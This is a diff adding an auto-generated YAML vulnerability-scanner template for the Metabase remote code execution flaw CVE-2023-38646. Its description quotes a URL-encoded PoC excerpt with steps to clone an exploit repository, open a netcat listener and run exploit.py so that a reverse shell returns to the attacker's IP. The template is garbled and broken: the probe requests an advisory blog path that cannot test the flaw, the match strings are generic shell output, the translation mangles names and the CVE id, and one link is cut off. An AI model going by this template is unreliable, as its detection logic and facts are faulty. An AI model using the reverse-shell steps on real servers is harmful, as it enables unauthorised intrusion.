@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5814'
+Name: 'Metabase 远程代码执行漏洞（CVE-2023-38646）'
+CVEId: 'CVE-2023-38646'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/blog/security-advisory'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE — 2023 — 38646 PoC%3C/h1%3E
+  %3Cp%3E##描述%3C/p%3E
+  %3Cp%3E这是一个概念验证（RST）脚本，用于利用MetSYS（一种开源商业智能和数据分析工具）。Metrics允许用户可视化并与其数据交互，使其成为强大的数据分析平台。%3C/p%3E
+  %3Cp%3E该漏洞被指定为UTE-2023-38646，允许攻击者在服务器上执行任意命令，而无需任何身份验证。该缺陷的影响很严重，因为它允许以服务器的特权级别对服务器进行未经授权的访问。%3C/p%3E
+  %3Cp%3E##概念验证（RST）步骤%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3E** 克隆此存储库 **%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/threatHNTR/CVE-2023-38646.git
+  %3C/pre%3E
+  %3Cp%3E** 导航至存储库 **%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecd CVE-2023-38646
+  %3C/pre%3E
+  %3Cp%3E** 在运行脚本之前，请设置Netcat收件箱 **%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Enc -nlvp chosen-port
+  %3C/pre%3E
+  %3Cp%3E** 运行脚本 **%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython3 exploit.py -u http://target-metabase-server -i your-ip-address -p chosen-port
+  %3C/pre%3E
+  %3Cp%3E** 利用 **：该脚本将尝试向目标Metrics服务器发送反向Shell。如果成功，您的机器上将收到一个shell。请随时更改有效负载以尝试不同的反向Shell。%3C/p%3E
+  %3Ch1%3E# 参考文献%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Cp%3EGitHub咨询：https://github.com/advisories/GHSA-jg32-8h6w-x7vg%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3EMetrics咨询：https://www.metabase.com/blog/security-advisory%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3EMetrics GitHub：https://git
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10417）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110417
+  https://github.com/threatHNTR/CVE-2023-38646
+  https://github.com/threatHNTR/CVE-2023-38646.git
+  https://github.com/advisories/GHSA-jg32-8h6w-x7vg%3C/p%3E
+  https://github.com/metabase/metabase%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Metabase 远程代码执行漏洞（CVE-2023-38646）
+    Description: |
+      【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE — 2023 — 38646 PoC%3C/h1%3E
+      %3Cp%3E##描述%3C/p%3E
+      %3Cp%3E这是一个概念验证（RST）脚本，用于利用MetSYS（一种开源商业智能和数据分析工具）。Metrics允许用户可视化并与其数据交互，使其成为强大的数据分析平台。%3C/p%3E
+      %3Cp%3E该漏洞被指定为UTE-2023-38646，允许攻击者在服务器上执行任意命令，而无需任何身份验证。该缺陷的影响很严重，因为它允许以服务器的特权级别对服务器进行未经授权的访问。%3C/p%3E
+      %3Cp%3E##概念验证（RST）步骤%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3E** 克隆此存储库 **%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/threatHNTR/CVE-2023-38646.git
+      %3C/pre%3E
+      %3Cp%3E** 导航至存储库 **%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecd CVE-2023-38646
+      %3C/pre%3E
+      %3Cp%3E** 在运行脚本之前，请设置Netcat收件箱 **%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Enc -nlvp chosen-port
+      %3C/pre%3E
+      %3Cp%3E** 运行脚本 **%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython3 exploit.py -u http://target-metabase-server -i your-ip-address -p chosen-port
+      %3C/pre%3E
+      %3Cp%3E** 利用 **：该脚本将尝试向目标Metrics服务器发送反向Shell。如果成功，您的机器上将收到一个shell。请随时更改有效负载以尝试不同的反向Shell。%3C/p%3E
+      %3Ch1%3E# 参考文献%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Cp%3EGitHub咨询：https://github.com/advisories/GHSA-jg32-8h6w-x7vg%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3EMetrics咨询：https://www.metabase.com/blog/security-advisory%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3EMetrics GitHub：https://git
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10417）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10417)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10417). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
